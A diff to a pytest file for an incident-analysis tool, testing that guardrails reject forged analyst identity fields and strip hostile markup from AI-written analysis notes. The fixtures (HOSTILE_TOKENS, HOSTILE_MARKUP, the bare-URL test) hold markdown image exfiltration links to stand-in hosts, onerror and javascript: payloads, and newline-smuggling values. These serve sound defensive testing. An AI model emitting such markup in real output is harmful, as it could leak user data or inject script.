@@ -9,6 +9,7 @@ from pathlib import Path
 from typing import Any
 
 import pytest
+from pydantic import ValidationError
 
 from sentinel_analysis.guardrails import NoteRejectedError, apply_note, raised_severity
 from sentinel_udm import AnalysisNote, IncidentBundle, dump, ids
@@ -95,16 +96,53 @@ def test_note_for_another_incident_is_rejected(
     assert exc.value.code == "analysis_incident_mismatch"
 
 
-@pytest.mark.parametrize(
-    "name", ["x](https://evil.example)", "a b", "name\nwith newline", "<b>", "-x", "a" * 65]
-)
-def test_unsafe_analyst_name_is_rejected(
-    bundle: IncidentBundle, note_raw: dict[str, Any], name: str
+HOSTILE_TOKENS = [
+    "x](https://evil.example)",
+    "a b",
+    "name\nwith newline",
+    "1.0\n",
+    "<b>",
+    "-x",
+    "**bold**",
+    "a" * 65,
+]
+
+
+@pytest.mark.parametrize("field", ["name", "version", "model"])
+@pytest.mark.parametrize("value", HOSTILE_TOKENS)
+def test_hostile_analyst_identity_is_rejected_at_parse(
+    note_raw: dict[str, Any], field: str, value: str
 ) -> None:
-    analyst = {**note_raw["analyst"], "name": name}
+    if field == "model" and value.isalnum():
+        value = "a" * 129  # a model ID may be up to 128 characters
+    analyst = {**note_raw["analyst"], field: value}
+    with pytest.raises(ValidationError):
+        _note(note_raw, analyst=analyst)
+
+
+@pytest.mark.parametrize("field", ["name", "version"])
+@pytest.mark.parametrize("value", HOSTILE_TOKENS)
+def test_guardrail_rechecks_analyst_tokens_itself(
+    bundle: IncidentBundle, note: AnalysisNote, field: str, value: str
+) -> None:
+    """Defence in depth: a note built without validation still cannot smuggle text into a reason."""
+    forged = note.model_copy(update={"analyst": note.analyst.model_copy(update={field: value})})
     with pytest.raises(NoteRejectedError) as exc:
-        apply_note(bundle, _note(note_raw, analyst=analyst))
-    assert exc.value.code == "analyst_name_unsafe"
+        apply_note(bundle, forged)
+    assert exc.value.code == "analyst_identity_unsafe"
+    assert value not in str(exc.value)
+
+
+def test_raise_reason_never_names_the_model(
+    bundle_raw: dict[str, Any], note_raw: dict[str, Any]
+) -> None:
+    bundle = _bundle_at(bundle_raw, 3)
+    analyst = {**note_raw["analyst"], "model": "vendor/model-x@2026-11"}
+    result = apply_note(bundle, _note(note_raw, analyst=analyst))
+    added = result.triage_reasons[len(bundle.triage_reasons) :]
+    assert len(added) == 1
+    assert "vendor/model-x" not in added[0]
+    assert "analyst-agent:hypothesis 0.1.0" in added[0]
 
 
 def test_note_without_claims_is_accepted(bundle: IncidentBundle, note_raw: dict[str, Any]) -> None:
@@ -201,6 +239,73 @@ def test_a_note_cannot_replace_another(bundle: IncidentBundle, note_raw: dict[st
     with pytest.raises(NoteRejectedError) as exc:
         apply_note(once, _note(note_raw, summary="a different story"))
     assert exc.value.code == "note_id_conflict"
+
+
+# -------------------------------------------------------------------------- output hygiene
+
+HOSTILE_MARKUP = (
+    "[click](https://evil.example) ![x](https://exfil.example/?d=1) <img src=x onerror=y>"
+)
+
+
+def _assert_inert(text: str) -> None:
+    for fragment in ("http", "evil.example", "exfil", "](", "![", "<", ">", "onerror"):
+        assert fragment not in text, (fragment, text)
+
+
+def test_model_output_is_sanitised_before_it_is_stored(
+    bundle_raw: dict[str, Any], note_raw: dict[str, Any]
+) -> None:
+    bundle = _bundle_at(bundle_raw, 3)
+    claims = copy.deepcopy(note_raw["claims"])
+    claims[0]["statement"] = f"dumped {HOSTILE_MARKUP}"
+    hunts = copy.deepcopy(note_raw["hunt_queries"])
+    hunts[0]["purpose"] = f"look {HOSTILE_MARKUP}"
+    note = _note(note_raw, summary=f"see {HOSTILE_MARKUP}", claims=claims, hunt_queries=hunts)
+
+    result = apply_note(bundle, note)
+    assert result.analysis is not None
+    stored = result.analysis[0]
+    assert stored.summary.startswith("see click")
+    assert stored.claims[0].statement.startswith("dumped click")
+    assert stored.hunt_queries is not None
+    assert stored.hunt_queries[0].purpose.startswith("look click")
+    for text in (stored.summary, stored.claims[0].statement, stored.hunt_queries[0].purpose):
+        _assert_inert(text)
+    assert stored.hunt_queries[0].query == note.hunt_queries[0].query  # type: ignore[index]
+    _assert_inert(result.incident.desc[len(bundle.incident.desc) :])
+    assert check_integrity(result) == []
+
+
+def test_bare_urls_are_replaced(bundle: IncidentBundle, note_raw: dict[str, Any]) -> None:
+    text = "fetch https://exfil.example/a?b=1 or www.evil.example or javascript:alert(1) now"
+    result = apply_note(bundle, _note(note_raw, summary=text))
+    assert result.analysis is not None
+    assert result.analysis[0].summary == (
+        "fetch [url removed] or [url removed] or [url removed] now"
+    )
+
+
+def test_clean_note_is_stored_unchanged(bundle: IncidentBundle, note: AnalysisNote) -> None:
+    result = apply_note(bundle, note)
+    assert result.analysis == (note,)
+
+
+def test_redelivered_hostile_note_is_still_idempotent(
+    bundle: IncidentBundle, note_raw: dict[str, Any]
+) -> None:
+    note = _note(note_raw, summary=f"see {HOSTILE_MARKUP}")
+    once = apply_note(bundle, note)
+    assert apply_note(once, note) == once
+
+
+def test_markup_only_text_keeps_a_placeholder(
+    bundle: IncidentBundle, note_raw: dict[str, Any]
+) -> None:
+    result = apply_note(bundle, _note(note_raw, summary="<script>x</script>![a](b)"))
+    assert result.analysis is not None
+    assert result.analysis[0].summary
+    _assert_inert(result.analysis[0].summary)
 
 
 # -------------------------------------------------------------------------- proposals
